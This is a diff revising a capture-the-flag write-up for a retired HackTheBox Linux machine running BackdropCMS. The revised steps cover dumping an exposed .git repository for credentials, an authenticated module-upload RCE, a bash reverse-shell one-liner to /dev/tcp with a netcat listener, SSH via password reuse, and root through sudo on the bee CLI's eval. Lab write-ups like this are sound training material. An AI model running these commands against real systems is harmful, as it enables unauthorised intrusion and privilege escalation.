@@ -4,53 +4,54 @@ platform: HackTheBox
 os: Linux
 difficulty: Easy
 status: published
-tags: [htb, linux, git, backdrop-cms, sudo]
-summary: An exposed .git directory leaks a Backdrop CMS password; the admin panel plus a sudo-allowed bee command leads to root.
+tags: [htb, linux, git, backdrop-cms, rce, password-reuse, sudo, bee]
+summary: An exposed .git leaks BackdropCMS credentials; an authenticated CMS RCE gives a shell, password reuse gives SSH, and a sudo-allowed bee binary gives root.
 ---
 
 > Retired machine. Credentials and flags redacted - solve it yourself.
 
 ## Summary
-Exposed `.git/` leaks a Backdrop CMS DB password and a support email. Those log into the admin panel. A `sudo`-allowed `bee` command on the box gives root.
+An exposed `.git` repository leaks BackdropCMS credentials. An authenticated CMS RCE (malicious module upload) lands a `www-data` shell. The user `johncusack` reused the CMS password for SSH, and a passwordless `sudo` on the `bee` binary (which evaluates PHP) gives root.
 
 ## Enumeration
 ```bash
-nmap -sC -sV -p- 10.129.40.156 -v
+nmap -sV -A 10.10.11.58
 ```
 ```
-22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu
-80/tcp open  http  Apache httpd 2.4.41
-|  http-git: Git repository found at /.git/
+22/tcp open  ssh
+80/tcp open  http
 ```
-- Site: a login form with password-reset-by-email. Running **Backdrop CMS 1.0**.
-- Gobuster found extra endpoints but nothing critical.
+Web enum found `/core`, `/profiles`, `/webconfig`, `/admin`, and an open **`.git`** repository.
+
+Dump it and read the config:
+```bash
+python3 git-dumper.py http://10.10.11.58/.git/ -output
+cat settings.php      # DB creds: root / <redacted>
+```
 
 ## Foothold
-- Exposed Git repo:
+- CMS identified as **BackdropCMS v1.27.1**.
+- `searchsploit backdrop` → authenticated RCE (malicious module archive upload).
+- Log into the admin panel with the leaked creds, upload the malicious module, trigger the web shell:
 ```bash
-curl http://10.129.40.156/.git/HEAD
+nc -lvp 4545
+bash -c 'bash -i >& /dev/tcp/10.10.14.22/4545 0>&1'   # shell as www-data
 ```
-- Dumped the repo and grepped for secrets:
-```bash
-grep -R 'password' .   # settings.php → mysql://root:<redacted>@127.0.0.1/backdrop
-```
-- Also found a support email in the repo that mapped to a real user account.
-- Logged into the Backdrop **admin panel** using that email + the DB password.
-- Admin panel was restricted (couldn't upload modules / edit PHP freely).
 
 ## Privilege Escalation
-- SSH'd in as a discovered user account.
+- Valid local accounts: `johncusack`, `jobert`.
+- **Password reuse:** the CMS password works for SSH as `johncusack`.
 ```bash
-sudo -l
-# (ALL : ALL) /usr/local/bin/bee
+ssh johncusack@10.10.11.58
+sudo -l      # (ALL) NOPASSWD: /usr/local/bin/bee
 ```
-- `bee` is Backdrop's CLI and can evaluate PHP → run commands as root:
+- `bee` (Backdrop's CLI) can evaluate PHP → run a shell as root:
 ```bash
-cd /var/www/html/
-sudo /usr/local/bin/bee ev "system('cat /root/root.txt')"
+sudo bee --root="/var/www/html/" eval "system('/bin/bash')"
+cat /root/root.txt
 ```
 
 ## Lessons Learned
-- Always check for an exposed `/.git/` and dump it.
-- Reuse leaked DB creds against app logins.
-- `sudo -l` + GTFOBins-style abuse of app CLIs (`bee ev`) is a classic root path.
+- Always check for an exposed `/.git/` and dump it with git-dumper.
+- Password reuse between a CMS and system accounts is a common pivot.
+- Custom binaries allowed via sudo - especially ones with `eval`/`exec` - are a direct route to root.
